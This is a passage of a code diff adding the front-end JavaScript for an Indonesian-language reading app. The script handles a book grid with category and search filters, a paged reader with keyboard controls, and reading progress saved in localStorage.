+  terminal:'<svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="2"><polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/></svg>'
+};
+
+function tickClock(){ const now = new Date(); const p = n => String(n).padStart(2,'0'); document.getElementById('clock').textContent = `${p(now.getHours())}:${p(now.getMinutes())}:${p(now.getSeconds())}`; }
+setInterval(tickClock, 1000); tickClock();
+
+const drawer = document.getElementById('drawer'); const scrim = document.getElementById('scrim');
+document.getElementById('menuBtn').addEventListener('click', () => { drawer.classList.add('open'); scrim.classList.add('open'); });
+document.getElementById('drawerClose').addEventListener('click', () => { drawer.classList.remove('open'); scrim.classList.remove('open'); });
+scrim.addEventListener('click', () => { drawer.classList.remove('open'); scrim.classList.remove('open'); });
+
+let toastTimer = null;
+function toast(msg){ const el = document.getElementById('toast'); el.textContent = msg; el.classList.add('show'); clearTimeout(toastTimer); toastTimer = setTimeout(() => el.classList.remove('show'), 2200); }
+
+function saveProgress(){ try { localStorage.setItem(PROGRESS_KEY, JSON.stringify(progress)); } catch(e) {} }
+
+function updateStats(){
+  document.getElementById('statTotal').textContent = BOOKS.length;
+  const totalPages = BOOKS.reduce((a,b)=>a+b.pages.length,0);
+  document.getElementById('statPages').textContent = totalPages;
+}
+
+function buildChips(){
+  const cats = ['Semua', ...new Set(BOOKS.map(b=>b.category))];
+  document.getElementById('statCat').textContent = cats.length - 1;
+  const wrap = document.getElementById('chips'); wrap.innerHTML = '';
+  cats.forEach(cat => {
+    const c = document.createElement('button');
+    c.className = 'chip' + (cat === activeCat ? ' active' : '');
+    c.textContent = cat;
+    c.addEventListener('click', () => { activeCat = cat; buildChips(); renderGrid(); });
+    wrap.appendChild(c);
+  });
+}
+
+function renderGrid(){
+  const grid = document.getElementById('bookGrid'); grid.innerHTML = '';
+  const q = searchTerm.toLowerCase().trim();
+  const filtered = BOOKS.filter(b => {
+    const mCat = activeCat === 'Semua' || b.category === activeCat;
+    const mQ = !q || b.title.toLowerCase().includes(q) || b.author.toLowerCase().includes(q) || b.category.toLowerCase().includes(q);
+    return mCat && mQ;
+  });
+  if (filtered.length === 0) {
+    const e = document.createElement('div'); e.className = 'empty'; e.textContent = 'Tidak ada bacaan yang cocok.'; grid.appendChild(e); return;
+  }
+  filtered.forEach(book => {
+    const p = progress[book.id] || {};
+    const card = document.createElement('div');
+    card.className = 'book-card';
+    card.innerHTML = `
+      <div class="book-cover" style="background:${book.color}">
+        <span class="cover-cat">${book.category}</span>
+        <span class="cover-title">${book.title}</span>
+        <div class="cover-glyph">${ICONS[book.icon] || ICONS.code}</div>
+      </div>
+      <div class="book-info">
+        <span class="bk-author">${book.author}</span>
+        <div class="bk-meta">
+          <span class="bk-pages">${book.pages.length} HAL</span>
+          ${p.done ? '<span class="bk-done">SELESAI</span>' : ''}
+        </div>
+      </div>
+    `;
+    card.addEventListener('click', () => openReader(book));
+    grid.appendChild(card);
+  });
+}
+
+function escapeHtml(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+
+function formatParagraph(raw){
+  if (!raw) return '';
+  let s = String(raw);
+  s = s.replace(/\\n/g, '\n');
+  if (s.includes('```')) {
+    const parts = s.split('```');
+    let html = '';
+    for (let i = 0; i < parts.length; i++) {
+      if (i % 2 === 1) {
+        let code = parts[i].replace(/^[a-zA-Z0-9_+-]*\n/, '').trim();
+        html += '<pre class="code-block"><code>' + escapeHtml(code) + '</code></pre>';
+      } else {
+        let textPart = parts[i].trim();
+        if (textPart) {
+          textPart = escapeHtml(textPart);
+          textPart = textPart.replace(/\*\*([^*]+)\*\*/g, '<strong>$1</strong>');
+          textPart = textPart.replace(/`([^`]+)`/g, '<code>$1</code>');
+          html += '<p>' + textPart.replace(/\n/g, '<br>') + '</p>';
+        }
+      }
+    }
+    return html;
+  }
+  s = escapeHtml(s);
+  s = s.replace(/\*\*([^*]+)\*\*/g, '<strong>$1</strong>');
+  s = s.replace(/`([^`]+)`/g, '<code>$1</code>');
+  return '<p>' + s.replace(/\n/g, '<br>') + '</p>';
+}
+
+const reader = document.getElementById('reader');
+const rBody = document.getElementById('rBody');
+const rProgress = document.getElementById('rProgress');
+const rIndicator = document.getElementById('rIndicator');
+const rPrev = document.getElementById('rPrev');
+const rNext = document.getElementById('rNext');
+
+function openReader(book){
+  currentBook = book;
+  const saved = progress[book.id];
+  currentPage = (saved && typeof saved.page === 'number') ? Math.min(saved.page, book.pages.length - 1) : 0;
+  document.getElementById('rCat').textContent = book.category;
+  document.getElementById('rTitle').textContent = book.title;
+  document.getElementById('rAuthor').textContent = book.author;
+  renderPage();
+  reader.classList.add('open');
+  document.body.style.overflow = 'hidden';
+}
+
+function closeReader(){
+  reader.classList.remove('open');
+  document.body.style.overflow = '';
+  currentBook = null;
+  renderGrid();
+}
+
+function renderPage(){
+  if (!currentBook) return;
+  const total = currentBook.pages.length;
+  const page = currentBook.pages[currentPage];
+  rBody.innerHTML = `<span class="page-num">Halaman ${currentPage+1} dari ${total}</span>` + page.map(p => formatParagraph(p)).join('');
+  rBody.scrollTop = 0;
+  const pct = ((currentPage+1)/total)*100;
+  rProgress.style.width = pct + '%';
+  rIndicator.textContent = `${currentPage+1}/${total}`;
+  rPrev.disabled = currentPage === 0;
+  const isLast = currentPage === total - 1;
+  rNext.classList.toggle('done', isLast);
+  rNext.innerHTML = isLast
+    ? '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><polyline points="20 6 9 17 4 12"/></svg>'
+    : '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><polyline points="9 18 15 12 9 6"/></svg>';
+  const prev = progress[currentBook.id] || {};
+  progress[currentBook.id] = { page: currentPage, done: isLast ? true : (prev.done || false) };
+  saveProgress();
+}
+
+rPrev.addEventListener('click', () => { if (currentPage > 0) { currentPage--; renderPage(); } });
+rNext.addEventListener('click', () => {
+  if (!currentBook) return;
+  if (currentPage < currentBook.pages.length - 1) { currentPage++; renderPage(); }
+  else { toast('Bacaan selesai.'); closeReader(); }
+});
+document.getElementById('rClose').addEventListener('click', closeReader);
+reader.addEventListener('click', e => { if (e.target === reader) closeReader(); });
+document.addEventListener('keydown', e => {
+  if (!reader.classList.contains('open')) return;
+  if (e.key === 'Escape') closeReader();
+  if (e.key === 'ArrowLeft') rPrev.click();
+  if (e.key === 'ArrowRight') rNext.click();
+});
+
+document.getElementById('searchInput').addEventListener('input', e => { searchTerm = e.target.value; renderGrid(); });
+
+buildChips();
+renderGrid();
+updateStats();
+</script>
+</body>
+</html>
